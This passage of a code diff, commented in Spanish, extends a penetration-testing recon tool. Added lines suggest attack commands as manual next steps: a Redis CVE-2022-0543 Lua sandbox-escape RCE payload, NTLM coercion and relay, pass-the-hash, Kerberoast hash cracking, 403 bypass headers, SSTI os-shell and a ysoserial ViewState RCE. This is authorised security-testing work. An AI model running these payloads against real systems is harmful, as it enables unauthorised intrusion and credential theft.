+        return None, "-v2c"
     if not Path(SNMP_WORDLIST).is_file():
         res["next"].append(f"onesixtyone -c <wordlist> {ip}   # instala seclists o pasa --snmp-wordlist FICHERO")
-        return None
+        return None, "-v2c"
     rc, out = run_capture(["onesixtyone", "-c", SNMP_WORDLIST, ip], timeout=90)
     _step(res, f"onesixtyone -c {SNMP_WORDLIST} {ip}", rc == 0, out,
           note="'public' no respondió → fuerza bruta de community con la wordlist (manda toda por UDP a la vez)")
@@ -7092,7 +7259,7 @@ def _snmp_find_community(res, ip, deep=True):
         res["findings"].append(("alta", _comms_f))
         _attach_cmd(res, _comms_f, [
             f"snmpbulkwalk -v2c -c {comms[0]} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # vuelca el árbol con la community buena y busca secretos"])
-    return comms[0] if comms else None
+    return (comms[0] if comms else None), "-v2c"   # onesixtyone usa v2c → el árbol se vuelca por v2c
 
 
 def fp_snmp(ip, ports, services, host, deep):
@@ -7101,11 +7268,13 @@ def fp_snmp(ip, ports, services, host, deep):
         res["missing"].append("snmpwalk (snmp)")
         res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip} ; snmpbulkwalk -v2c -c COMMUNITY {ip}")
         return res
-    comm = _snmp_find_community(res, ip, deep)   # 'public', o la que saque onesixtyone (solo si deep), o None
+    comm, snmp_ver = _snmp_find_community(res, ip, deep)   # ('public'/community/None, '-v2c'|'-v1')
     if comm:
-        res["findings"].append(("alta", f"SNMP: community de lectura válida — '{comm}' (el árbol SNMP es accesible)"))
-        _snmp_walk_juicy(res, ip, comm)    # con la community buena → walk a los OIDs jugosos
-        res["next"].append(f"snmpbulkwalk -v2c -c {comm} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # volcar todo y buscar secretos")
+        _vtag = " (solo SNMPv1)" if snmp_ver == "-v1" else ""
+        res["findings"].append(("alta", f"SNMP: community de lectura válida — '{comm}'{_vtag} (el árbol SNMP es accesible)"))
+        _snmp_walk_juicy(res, ip, comm, snmp_ver)    # con la community buena → walk a los OIDs jugosos (misma versión)
+        _bulkcmd = "snmpbulkwalk -v2c" if snmp_ver == "-v2c" else "snmpwalk -v1"   # GETBULK no existe en v1
+        res["next"].append(f"{_bulkcmd} -c {comm} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # volcar todo y buscar secretos")
         # A#3 SNMP loot: parse de los OIDs jugosos que _snmp_walk_juicy capturó en res["steps"]
         _snmp_combined = "\n".join(s.get("output", "") for s in res["steps"]
                                    if "snmpwalk" in s.get("cmd", ""))
@@ -7160,6 +7329,9 @@ def fp_redis(ip, ports, services, host, deep):
                 res["next"] += [
                     f"redis-cli -h {ip} -p {port} CONFIG GET dir   # ruta de trabajo (abuso RCE vía webshell/SSH key)",
                     f"redis-cli -h {ip} -p {port} --scan   # volcar claves",
+                    # CVE-2022-0543: en Redis de Debian/Ubuntu el sandbox de Lua está roto (package sigue
+                    # accesible) → RCE sin auth con EVAL. Ajusta la ruta de liblua5.1 (dpkg -L liblua5.1-0).
+                    f"redis-cli -h {ip} -p {port} EVAL 'local io_l = package.loadlib(\"/usr/lib/x86_64-linux-gnu/liblua5.1.so.0\",\"luaopen_io\"); local io = io_l(); local f = io.popen(\"id\",\"r\"); local r = f:read(\"*a\"); f:close(); return r' 0   # CVE-2022-0543 (Debian/Ubuntu, escape del sandbox Lua) → RCE sin auth (paso MANUAL)",
                 ]
             elif "NOAUTH" in out:
                 res["findings"].append(("info", f"Redis {port}: requiere contraseña (NOAUTH)"))
@@ -7503,8 +7675,8 @@ def fp_rdp(ip, ports, services, host, deep):
         _step(res, f"nmap {lbl}", True, txt,
               note="NLA/cifrado y datos NTLM (hostname, dominio, versión) que ya sacó nmap")
     res["next"] += [
-        f"xfreerdp /v:{ip} /u:USER /p:PASS +clipboard /cert:ignore   # conectar con credenciales",
-        f"xfreerdp /v:{ip} /u:USER /pth:HASH +clipboard /cert:ignore   # conectar con hash NTLM (pass-the-hash)",
+        f"{_rdp_bin()} /v:{ip} /u:USER /p:PASS +clipboard /cert:ignore   # conectar con credenciales",
+        f"{_rdp_bin()} /v:{ip} /u:USER /pth:HASH +clipboard /cert:ignore   # conectar con hash NTLM (pass-the-hash)",
     ]
     return res
 
@@ -7646,6 +7818,17 @@ def fp_msrpc(ip, ports, services, host, deep):
         # confirmó que no hay nada.
         res["next"].append(
             f"impacket-rpcdump {ip} | grep -iE 'MS-RPRN|MS-PAR|MS-EFSR|spool'   # ¿expone superficie de coacción NTLM? (PrinterBug/PetitPotam)")
+    # En un DC sin spooler ni MS-EFSR (PetitPotam parcheado) la superficie de coacción NO es cero:
+    # DFSCoerce (MS-DFSNM, el servicio DFS Namespace que corre en CASI TODO DC) y ShadowCoerce
+    # (MS-FSRVP, si está habilitado) siguen coaccionando NTLM, y el check spooler/EFSR de arriba no
+    # los cubre. Coacción AUTENTICADA (hace falta una cuenta de dominio). Solo en DCs. (#falso neg real)
+    if not coerce and is_domain_controller(services):
+        res["next"].append(
+            f"coercer coerce -u USER -p PASS -d DOMINIO --target-ip {ip} --listener-ip TU_IP   # rpcdump no vio "
+            "spooler/MS-EFSR, pero en un DC DFSCoerce (MS-DFSNM, servicio DFS casi siempre activo) y ShadowCoerce "
+            "(MS-FSRVP, si está habilitado) suelen coaccionar NTLM aunque PetitPotam esté parcheado — coercer "
+            f"prueba ambos (alternativa: python3 dfscoerce.py -u USER -p PASS -d DOMINIO TU_IP {ip}). Combina con "
+            "relay a LDAPS/CA (paso MANUAL/activo)")
     res["next"] += [
         f"impacket-wmiexec DOMINIO/USER:PASS@{ip}   # RCE por WMI — NECESITA admin LOCAL en el objetivo, NO basta una cuenta de dominio estándar (si no, 'rpc_s_access_denied'). DOMINIO/ opcional en un Windows suelto sin AD",
         f"impacket-wmiexec -hashes :HASH DOMINIO/USER@{ip}   # RCE por WMI con hash NTLM (pass-the-hash) — mismos requisitos de admin local que arriba",
@@ -7718,8 +7901,12 @@ def fp_mssql(ip, ports, services, host, deep):
             imps = _parse_enum_impersonate(_mper["enum_impersonate"])
             if imps:
                 _mhit = True
-                _mi_txt = (f"MSSQL: la cuenta '{_m_auth}' puede IMPERSONAR a {', '.join(imps[:5])} "
-                           "(EXECUTE AS LOGIN). Si alguno es sysadmin → RCE. Se confirma con nxc -M mssql_priv (ACTION=enum_priv) o a mano")
+                # imps = pares (grantee, target). nxc lista TODAS las concesiones IMPERSONATE del
+                # servidor, no solo las de la cuenta autenticada → no se atribuye a _m_auth.
+                _imp_disp = ", ".join(f"{g} → {t}" if t else g for g, t in imps[:5])
+                _mi_txt = (f"MSSQL: concesiones IMPERSONATE (EXECUTE AS LOGIN) en el servidor: {_imp_disp}. "
+                           "Si un destino (o un login que éste pueda impersonar en cadena) es sysadmin → RCE. "
+                           "Se confirma con nxc -M mssql_priv (ACTION=enum_priv) o a mano")
                 res["findings"].append(("alta", _mi_txt))
                 _attach_cmd(res, _mi_txt, [
                     f"nxc mssql {ip} -u {shlex.quote(_m_auth)} -p '' -M mssql_priv -o ACTION=enum_priv   # paso MANUAL: enum_priv (la acción por defecto) solo ENUMERA la ruta de impersonación/db_owner hasta sysadmin; ACTION=privesc SÍ intenta convertirte en sysadmin — NUNCA se encadena solo"])
@@ -8192,18 +8379,32 @@ _VERSION_CVES = [
      "CVE-2020-7247", "critica",
      "OpenSMTPD ≤6.6.2: inyección por MAIL FROM → RCE remoto sin autenticar",
      "msf > use exploit/unix/smtp/opensmtpd_mailfrom ; searchsploit opensmtpd 6.6"),
+    # Exim 4.87-4.91 "Return of the WIZard" (CVE-2019-10149): el regex captura '4.90' de '4.90_1'
+    ("exim-wizard", re.compile(r"Exim\s+([\d.]+)", re.I),
+     lambda v: (not _ver_lt(v, "4.87")) and _ver_le(v, "4.91"),
+     "CVE-2019-10149", "critica",
+     "Exim 4.87-4.91: Return of the WIZard — RCE (local siempre; remoto con config no-default) vía "
+     "dirección de destino manipulada",
+     "searchsploit exim 4.9   # CVE-2019-10149, confirma la versión exacta"),
     # Microsoft RDP BlueKeep (Win7/Server 2008 R2 y anteriores)
     ("rdp-bluekeep", re.compile(r"Windows\s+(?:Server\s+)?(2003|2008(?:\s*R2)?|7|XP)", re.I),
      lambda _v: True,   # la rama de SO ya acota — no hay versión intra-SO que lo salve
      "CVE-2019-0708", "critica",
-     "RDP BlueKeep (Win7/2008 R2/XP): RCE pre-auth; corre la validación oficial por NSE antes de nada",
-     "nmap -p3389 --script rdp-vuln-ms12-020,cve-2019-0708 <ip>   # NSE validador (no explota)"),
+     "RDP BlueKeep (Win7/2008 R2/XP): RCE pre-auth; valida con el scanner msf cve_2019_0708_bluekeep (o rdpscan) antes de nada",
+     # NO existe un NSE 'cve-2019-0708' ni ningún script BlueKeep en nmap: pasarlo a --script aborta
+     # TODO el escaneo ('did not match a category, filename, or directory') y ms12-020 ni corre. Se
+     # separa: ms12-020 por NSE (sí existe) y BlueKeep por el módulo msf cve_2019_0708_bluekeep, cuya
+     # acción por defecto 'Scan' solo DETECTA (la acción que puede tumbar el host es opt-in).
+     "nmap -p3389 --script rdp-vuln-ms12-020 <ip>   # MS12-020 (NSE). BlueKeep CVE-2019-0708: msfconsole -q -x 'use auxiliary/scanner/rdp/cve_2019_0708_bluekeep; set RHOSTS <ip>; run; exit' (detecta, no explota), o rdpscan <ip>"),
     # SMBGhost (Windows 10 1903/1909 y Server 2004)
     ("smbghost", re.compile(r"Windows\s+10\s+Version\s+(1903|1909|2004)", re.I),
      lambda _v: True,
      "CVE-2020-0796", "critica",
      "SMBv3 SMBGhost (Win10 1903/1909/Server 2004): LPE/RCE sobre SMBv3 comprimido",
-     "nmap -p445 --script smb-vuln-cve2020-0796 <ip>   # NSE validador"),
+     # No existe NSE 'smb-vuln-cve2020-0796' (los smb-vuln acaban en ms17-010/webexec): abortaría el
+     # escaneo igual que BlueKeep. Usamos la MISMA comprobación null-session que el propio palantir ya
+     # ejecuta en fp_smb ('-M smbghost' de nxc) para que la recomendación sea coherente con el check real.
+     "nxc smb <ip> -u '' -p '' -M smbghost   # 'Potentially vulnerable to SMBGhost' = SMB 3.1.1 + compresion (precondicion, no RCE)"),
     # PRTG Network Monitor <18.2.39 (mod 24/04/03)
     ("prtg", re.compile(r"PRTG(?:\s+Network\s+Monitor)?[^0-9]*(\d+\.\d+(?:\.\d+)?)", re.I),
      lambda v: _ver_lt(v, "18.2.39"),
@@ -8222,6 +8423,14 @@ _VERSION_CVES = [
      "CVE-2018-15473", "media",
      "OpenSSH <7.8: enumeración de usuarios por diferencia de tiempos (SSH2_MSG_USERAUTH_REQUEST)",
      "python3 CVE-2018-15473.py -l users.txt <ip>   # o patator ssh_login user=FILE0 … 0=users.txt"),
+    # OpenSSH regreSSHion (CVE-2024-6387): RCE pre-auth como root, 8.5p1..9.7p1 en glibc Linux.
+    # OJO: muchas distros backportan el parche MANTENIENDO el banner → por eso es CANDIDATO, no confirmado.
+    ("openssh-regresshion", re.compile(r"OpenSSH[_\s]+([\d.]+p?\d*)", re.I),
+     lambda v: (not _ver_lt(v, "8.5")) and _ver_lt(v, "9.8"),
+     "CVE-2024-6387", "alta",
+     "OpenSSH 8.5p1-9.7p1 (glibc Linux): regreSSHion, RCE pre-auth como root (race en el signal handler) "
+     "— CANDIDATO: muchas distros backportan el fix sin cambiar el banner; verifica distro/glibc",
+     "ssh-audit <ip>   # confirma versión real; explotación probabilística (CVE-2024-6387)"),
     # vsftpd 2.3.4 backdoor
     ("vsftpd-234", re.compile(r"vsftpd\s+([\d.]+)", re.I),
      lambda v: _ver_tuple(v) == (2, 3, 4),
@@ -8251,6 +8460,8 @@ _CVE_CVSS = {
     "CVE-2011-2523": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # vsftpd 2.3.4 backdoor → 9.8
     "CVE-2014-6271": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # Shellshock → 9.8
     "CVE-2018-15473": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",   # OpenSSH userenum → 5.3
+    "CVE-2024-6387": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H",    # OpenSSH regreSSHion → 8.1
+    "CVE-2019-10149": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",   # Exim WIZard → 9.8
     "CVE-2018-9276": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H",    # PRTG cmdinj (admin) → 7.2
     "CVE-2010-2861": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",    # ColdFusion LFI → 7.5
 }
@@ -8410,7 +8621,7 @@ def _mitre_tags(all_findings):
 # Idea minada de adscan (posture_score.py): un KPI 0-100 defendible. OJO (anti-patrón de adscan
 # corregido): adscan lo calcula sobre compromiso CONFIRMADO; palantir NO explota, así que esto es
 # una heurística de EXPOSICIÓN a partir de señales DETECTADAS, etiquetada como tal — nunca una
-# medida de compromiso. 100 = menos expuesto. Desglose auditable (components) + suelo crítico.
+# medida de compromiso. 100 = menos expuesto. Desglose auditable (components) + ventana por severidad.
 _POSTURE_W = {"critica": 25, "alta": 10, "media": 4, "info": 1, "baja": 1}
 
 
@@ -8463,6 +8674,20 @@ def _posture_score(all_findings):
     return {"score": score, "band": _posture_band(score), "components": counts, "weighted": round(pressure)}
 
 
+def _posture_breakdown(pt):
+    """Desglose AUDITABLE del score de exposición, para tooltip/MD: cuántos hallazgos de cada
+    severidad entraron y la presión total que produjeron. A propósito NO imprime 'peso×n' (sería
+    deshonesto: la presión está amortiguada por volumen, Σ peso·(1+ln n), no Σ peso·n — un lector
+    que multiplicara no cuadraría con 'presión'). Solo conteos + presión. '' si no hay componentes.
+    Usa SOLO datos ya devueltos por _posture_score (no recalcula nada). Puro."""
+    comp = (pt or {}).get("components") or {}
+    if not comp:
+        return ""
+    parts = "; ".join(f"{v} {k}" for k, v in sorted(comp.items(), key=lambda kv: SEV_ORDER.get(kv[0], 9)))
+    return (f"{parts} → presión {pt['weighted']} (la banda la fija la peor severidad presente; "
+            "el volumen posiciona dentro de ella con rendimientos decrecientes)")
+
+
 # ─────────────────── Confianza por hallazgo (ortogonal a la severidad) ───────────────────
 # La SEVERIDAD dice cuánto DAÑO haría un hallazgo; la CONFIANZA, cuánta CERTEZA hay de que es real.
 # Son ejes independientes: una crítica puede ser solo "heurística" (candidato por versión, a validar)
@@ -8511,9 +8736,12 @@ _SEVERITY_METHOD_LINES = [
     "hallazgo, NO es un CVSS salvo donde se indique.",
     "CVSS: se muestra (' · CVSS x.x') solo junto a un CVE con vector oficial NVD v3.1 conocido; es "
     "el único número verificable del informe. Un CVE sin vector no muestra CVSS (no se inventa).",
-    "Exposición (0-100): heurística de triage a partir de señales DETECTADAS (pesos crítica=25, "
-    "alta=10, media=4, info=1; techo 70; suelo crítico si hay ≥1 crítica). 100 = menos expuesto. "
-    "NO es una medida de compromiso confirmado — palantir detecta y recomienda, nunca explota.",
+    "Exposición (0-100): heurística de triage a partir de señales DETECTADAS. Pesos por severidad "
+    "(crítica=25, alta=10, media=4, info/baja=1) con rendimientos DECRECIENTES por volumen —cada "
+    "hallazgo extra de una severidad pesa menos: presión = Σ peso·(1+ln n); score = 100 − presión. "
+    "La BANDA la fija la PEOR severidad presente mediante una ventana (crítica→20-59, alta→40-59, "
+    "media→60-79, info/baja→80-99) y el volumen posiciona DENTRO de ella. 100 = sin hallazgos (menos "
+    "expuesto). NO es una medida de compromiso confirmado — palantir detecta y recomienda, nunca explota.",
     "Apéndice ATT&CK: mapeo heurístico hallazgo→técnica MITRE por patrón; orientativo para el "
     "informe, no exhaustivo.",
     "Confianza (confirmado / inferido / heurístico): eje ORTOGONAL a la severidad — no es cuánto daño "
@@ -8626,7 +8854,7 @@ _ACL_ABUSE_REF = [
      "steps": [
          "bloodyAD … set object VICTIMA servicePrincipalName -v 'HTTP/kerb.DOM'   # 1) planta un SPN",
          "impacket-GetUserSPNs -request-user VICTIMA -dc-ip DC DOM/ME:'PASS' -outputfile tgs.hash   # 2) pide el TGS",
-         "hashcat -m 13100 tgs.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline",
+         "hashcat -m 13100 tgs.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (RC4; si el hash es $krb5tgs$18$/$17$ = AES, usa -m 19700/19600)",
          "bloodyAD … set object VICTIMA servicePrincipalName   # 4) LIMPIEZA: borra el SPN (sin -v lo quita)",
      ]},
     {"edge": "GenericWrite / GenericAll sobre una CUENTA → AS-REP roast dirigido",
@@ -8634,7 +8862,7 @@ _ACL_ABUSE_REF = [
      "steps": [
          "bloodyAD … add uac VICTIMA -f DONT_REQ_PREAUTH   # 1) desactiva la pre-auth de VICTIMA",
          "impacket-GetNPUsers DOM/VICTIMA -no-pass -request -dc-ip DC -format hashcat -outputfile asrep.hash   # 2) pide el AS-REP",
-         "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline",
+         "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (RC4; si el hash es $krb5asrep$18$/$17$ = AES, usa -m 32100)",
          "bloodyAD … remove uac VICTIMA -f DONT_REQ_PREAUTH   # 4) LIMPIEZA: restaura la pre-auth",
      ]},
     {"edge": "GenericWrite / GenericAll / AddKeyCredentialLink → Shadow Credentials",
@@ -8722,6 +8950,10 @@ def _acl_abuse_ref_lines(all_findings):
 _SPF_IP4_RX = re.compile(r"\bip4:(\d{1,3}(?:\.\d{1,3}){3}(?:/\d{1,2})?)", re.I)
 _SPF_IP6_RX = re.compile(r"\bip6:([0-9A-Fa-f:]+(?:/\d{1,3})?)", re.I)
 _SPF_INCLUDE_RX = re.compile(r"\binclude:([a-z0-9_][a-z0-9._\-]*)", re.I)
+# 'redirect=' (RFC 7208) delega TODA la política SPF a otro dominio ('v=spf1 redirect=_spf.corp.com')
+# — tan común como include: para proveedores/subdominios. Sin esto esos TXT devolvían includes vacíos
+# y no se mapeaba ni un proveedor. El \b antes de redirect= basta: los mecanismos SPF van por espacios.
+_SPF_REDIRECT_RX = re.compile(r"\bredirect=([a-z0-9_][a-z0-9._\-]*)", re.I)
 _TXT_PROVIDER_HINTS = {
     "spf.protection.outlook.com": "Microsoft 365 / Exchange Online",
     "_spf.google.com": "Google Workspace",
@@ -8743,12 +8975,13 @@ _TXT_PROVIDER_HINTS = {
 
 def _parse_spf_record(txt_value):
     """Extrae de un TXT con pinta de SPF ('v=spf1 …') sus mecanismos clave:
-    IPs ip4:/ip6: + includes de terceros. Devuelve dict {ip4, ip6, includes}. Puro."""
+    IPs ip4:/ip6: + includes de terceros (y el modificador 'redirect=', que delega la política a otro
+    dominio igual que un include). Devuelve dict {ip4, ip6, includes}. Puro."""
     if not txt_value or "v=spf1" not in txt_value.lower():
         return {"ip4": [], "ip6": [], "includes": []}
     ip4 = sorted(dict.fromkeys(_SPF_IP4_RX.findall(txt_value)))
     ip6 = sorted(dict.fromkeys(_SPF_IP6_RX.findall(txt_value)))
-    incs = sorted(dict.fromkeys(_SPF_INCLUDE_RX.findall(txt_value)))
+    incs = sorted(dict.fromkeys(_SPF_INCLUDE_RX.findall(txt_value) + _SPF_REDIRECT_RX.findall(txt_value)))
     return {"ip4": ip4, "ip6": ip6, "includes": incs}
 
 
@@ -9021,6 +9254,13 @@ def _verb_tamper_tips(url, status, allow_header):
         for m in ("HEAD", "POST", "PUT", "PATCH"):
             tips.append(f"  curl -sIX {m} '{url}'   # ¿{m} esquiva el filtro de GET? (301/302/200 = bypass)")
         tips.append(f"  curl -s '{url}' -X POST -d 'x=y'   # GET→POST por $_REQUEST o Apache <Limit GET>")
+        # El verb-tampering es solo LA MITAD del bypass de ACL 40x. La otra mitad: normalización de
+        # ruta (el proxy filtra /admin pero el backend sirve /admin/. , /admin//, /admin/..;/ , /%2e/…)
+        # y cabeceras de reescritura/allow-list por IP que algunos front-ends respetan.
+        tips.append(f"  # normalización de ruta: {url}.  ·  {url}//  ·  {url}..;/  ·  {url}%2e/  (+ mayús/minús y sufijos ;.css /.json)")
+        tips.append(f"  curl -s '{url}' -H 'X-Original-URL: /<ruta>' ; curl -s '{url}' -H 'X-Rewrite-URL: /<ruta>'   # reescritura de proxy (IIS/nginx)")
+        tips.append(f"  curl -s '{url}' -H 'X-Forwarded-For: 127.0.0.1' -H 'X-Custom-IP-Authorization: 127.0.0.1'   # allow-list por IP de confianza")
+        tips.append(f"  nomore403 -u '{url}'   # automatiza toda la matriz de bypass 40x (path + cabeceras); alternativa: byp4xx")
     if dm:
         tips.append(f"# métodos peligrosos activos en {url}: {', '.join(dm)}")
         if "PUT" in dm:
@@ -9298,7 +9538,8 @@ def _ssti_tips(hits):
         return []
     tips = ["# SSTI candidates — prueba el polyglot y mira si se EVALÚA (no inyectes payload real aún):",
             "  polyglot: ${{<%[%'\"}}%\\.   y   {{7*7}} / ${7*7} / <%= 7*7 %> / #{7*7}  → ¿aparece 49?",
-            "  si 49 aparece: identifica el motor (tplmap -u '<url>?p=*') → Jinja2/Twig/Freemarker… → RCE"]
+            "  si 49 aparece: identifica el motor con SSTImap (vladko312/SSTImap, fork py3 mantenido — tplmap está muerto, era py2): "
+            "sstimap -u '<url>?p=*' → Jinja2/Twig/Freemarker… → -S shell / --os-shell = RCE"]
     for h in hits[:5]:
         tips.append(f"  · {h['where']} {h['name']} en {h['url'][:90]}")
     if len(hits) > 5:
@@ -10867,12 +11108,25 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         for label, sev, why_txt in missing_hdrs:
             res["findings"].append((sev, f"Web {port}: falta la cabecera {label} — {why_txt}"))
 
+    # Si la RAÍZ responde 401/403, el filtro de ACL es la primera barrera: antes el verb/path-tampering
+    # solo salía bajo --crawl, así que en la pasada rápida un 403 en la raíz no daba ni una pista de
+    # bypass. Ahora se emite aquí también (sin OPTIONS: allow_header vacío; las pistas de verbo/path/
+    # cabecera no lo necesitan). Son curl GET read-only + recomendación de nomore403.
+    if status_root in (401, 403):
+        _root_bp = _verb_tamper_tips(url, status_root, "")
+        if _root_bp:
+            res["findings"].append(("media", f"Web {port}: raíz devuelve {status_root} — prueba bypass de ACL 40x (verbo/normalización de ruta/cabeceras) en los pasos"))
+            res["next"] += _root_bp
+
     checks = (WEB_SENSITIVE["aspnet"] if _is_iis(p) else []) + WEB_SENSITIVE["any"]
+    _forbidden_sensitive = []   # rutas sensibles que devuelven 403: el fichero ESTÁ, pero bloqueado → bypass
     for path, label, rx in checks:
         st, _h2, body = _http_get(f"{url}{path}")
         hit = _web_file_hit(st, body, rx)
         _step(res, f"GET {url}{path}", hit, f"HTTP {st}" + (("\n" + body[:400]) if hit else ""),
               note=f"comprobar (solo lectura) si está expuesto: {label}")
+        if not hit and st in (401, 403):
+            _forbidden_sensitive.append((path, label))
         if hit:
             sev = "alta" if any(k in path for k in ("web.config", ".git", ".env", "elmah", "trace", ".svn", ".hg")) else "media"
             _ftxt = f"Web {port}: {label} — {url}{path}"
@@ -10890,6 +11144,17 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
                 _attach_cmd(res, _ftxt, [f"curl -s '{url}.DS_Store' | strings   # revela nombres de ficheros/carpetas ocultos del directorio (o: python3 -m ds_store '{url}.DS_Store')"])
             else:
                 _attach_cmd(res, _ftxt, [f"curl -sk '{url}{path}'   # lee el fichero expuesto (secretos/config)"])
+
+    # Un 401/403 en una ruta sensible NO es "no está": el recurso existe y está bloqueado por ACL →
+    # candidato nº1 a bypass (normalización de ruta / cabeceras de reescritura). Se emite UN hallazgo
+    # acotado con la ruta más jugosa y el nomore403 dirigido (read-only), sin spamear una pista por ruta.
+    if _forbidden_sensitive:
+        _fp0, _fl0 = _forbidden_sensitive[0]
+        _fb_f = (f"Web {port}: {len(_forbidden_sensitive)} ruta(s) sensible(s) devuelven 403 (existen pero "
+                 f"bloqueadas) — p.ej. {_fl0} en {url}{_fp0} → intenta bypass de ACL 40x")
+        res["findings"].append(("media", _fb_f))
+        _attach_cmd(res, _fb_f, _verb_tamper_tips(f"{url}{_fp0}", 403, "")[:4] or
+                    [f"nomore403 -u '{url}{_fp0}'   # matriz de bypass 40x (path + cabeceras)"])
 
     for path, label, rx in WEB_WELL_KNOWN:
         st, _h2, body = _http_get(f"{url}{path}")
@@ -10949,11 +11214,15 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         if _gst in (200, 400, 405) and _graphql_body_hit(_gb):
             _gtx = f"Web {port}: endpoint GraphQL en /{_gpath} — superficie de API no fuzzeable a ciegas"
             res["findings"].append(("media", _gtx))
-            _gq = '{"query":"{__schema{types{name}}}"}'
+            # Introspección PROFUNDA: __schema{types{name}} solo da NOMBRES de tipo, no la superficie
+            # real (qué queries/mutations se pueden llamar ni sus args). Pedimos queryType/mutationType
+            # + un nivel de fields{name,args{name}} → el operador ve las operaciones invocables de verdad.
+            _gq = '{"query":"{__schema{queryType{name}mutationType{name}types{name,fields{name,args{name}}}}}"}'
             _attach_cmd(res, _gtx, [
                 "curl -s '" + f"{url}{_gpath}" + "' -H 'Content-Type: application/json' -d '" + _gq +
-                "'   # introspección: vuelca el esquema completo (si está habilitada)",
-                f"graphw00f -t '{url}{_gpath}' -f -d   # huella del motor + detección de introspección (o: clairvoyance '{url}{_gpath}')"])
+                "'   # introspección: vuelca queries/mutations + campos y args (si está habilitada)",
+                f"graphw00f -t '{url}{_gpath}' -f -d   # huella del motor + detección de introspección (o: clairvoyance '{url}{_gpath}')",
+                f"graphql-cop -t '{url}{_gpath}' -o json   # auditoría (batching/field-suggestion/CSRF/debug) — FUNCIONA aunque la introspección esté deshabilitada"])
             break
 
     # W7 (SOLO LECTURA): ¿JWTs en el cuerpo raíz o en Set-Cookie? Decodifica solo el header y marca
@@ -10963,6 +11232,20 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         _jft = f"Web {port}: {_jtxt}"
         res["findings"].append((_jsev, _jft))
         _attach_cmd(res, _jft, [_jcmd])   # paso concreto (jwt_tool con el token real), no genérico
+
+    # W7b (SOLO LECTURA): ¿__VIEWSTATE en el cuerpo raíz? En IIS/ASP.NET un formulario con __VIEWSTATE
+    # (+ __VIEWSTATEGENERATOR) es un vector de deserialización → RCE si el machineKey es conocido/débil
+    # o la firma no lleva MAC. Solo se DETECTA pasivamente y se recomienda badsecrets (read-only); la
+    # explotación con ysoserial.net (cuando se recupera el machineKey) queda como paso MANUAL.
+    if "__VIEWSTATE" in (_body_root or ""):
+        _vsg_m = re.search(r'__VIEWSTATEGENERATOR"\s+value="([0-9A-Fa-f]+)"', _body_root or "")
+        _vsg = _vsg_m.group(1) if _vsg_m else "<__VIEWSTATEGENERATOR>"
+        _vs_f = (f"Web {port}: __VIEWSTATE presente (ASP.NET) — deserialización a RCE si el machineKey es "
+                 "conocido/débil o la firma va sin MAC")
+        res["findings"].append(("media", _vs_f))
+        _attach_cmd(res, _vs_f, [
+            f"badsecrets -u '{url}'   # ¿el __VIEWSTATE usa un machineKey conocido/débil? (badsecrets, port py3 de Blacklist3r — read-only)",
+            f"# con machineKey (de badsecrets o del web.config por LFI): ysoserial.exe -p ViewState -g TextFormattingRunProperties -c 'cmd' --generator={_vsg} --validationkey=<K> --validationalg=<ALG> --path=/<pagina.aspx>   → RCE (paso MANUAL)"])
 
     # Los escáneres LENTOS y opt-in (nikto/nuclei/wpscan/joomscan/katana) NO corren
     # aquí — van en fp_web_slow(), llamada aparte DESPUÉS del informe preliminar (ver
@@ -11173,10 +11456,13 @@ def _fp_web_cms(res, url, port, whatweb_out):
     if CMS_SCAN and cms == "wordpress":
         if have("wpscan"):
             info(f"wpscan contra {url} — puede tardar varios minutos")
+            # cb = config backups (wp-config.php.bak/.save/.swp → DB_USER/DB_PASSWORD en claro),
+            # dbe = db exports (volcados .sql accesibles). Ambos son de los mayores botines de WP y
+            # wpscan tiene detectores dedicados. Son GET read-only y van tras el opt-in --cms-scan.
             rc, out = run_capture(["wpscan", "--url", url, "--no-banner", "--random-user-agent",
-                                   "-e", "vp,vt,u", "-f", "json"], timeout=600)
-            _step(res, f"wpscan --url {url} -e vp,vt,u -f json", rc == 0, out,
-                  note="WPScan: versión/plugins/temas/usuarios + vulnerabilidades conocidas (--cms-scan: opt-in)")
+                                   "-e", "vp,vt,u,cb,dbe", "-f", "json"], timeout=600)
+            _step(res, f"wpscan --url {url} -e vp,vt,u,cb,dbe -f json", rc == 0, out,
+                  note="WPScan: versión/plugins/temas/usuarios + backups de config (cb) + exports de BD (dbe) + vulns conocidas (--cms-scan: opt-in)")
             summary = _wpscan_summary(out)
             if summary:
                 if summary["aborted"]:
@@ -11374,6 +11660,15 @@ def _fp_web_crawl(res, url, port, ip, target, hostname, _xu, whatweb_out):
                 # el crawl no vio nada por donde entre un reflejo.
                 if get_cands or crawled["forms"]:
                     res["next"] += _dalfox_recos(get_cands, crawled["form_details"], base_url=url, hostname=hostname or ip)
+                # N7b nuclei -dast: sqlmap/dalfox/arjun cubren UNA clase cada uno; el motor DAST de
+                # nuclei v3 fuzza los MISMOS parámetros descubiertos contra un abanico mucho más amplio
+                # (SSTI/SSRF/SQLi/XSS/CRLF/LFI/open-redirect) en una sola pasada autorizada. Recomendado,
+                # no ejecutado (igual que sqlmap/dalfox) — manda payloads, así que lo lanza el operador.
+                if get_cands:
+                    _dast_urls = " ".join(shlex.quote(u) for u in get_cands[:15])
+                    res["next"].append(
+                        f"printf '%s\\n' {_dast_urls} > params.txt; nuclei -l params.txt -dast -rl 50 "
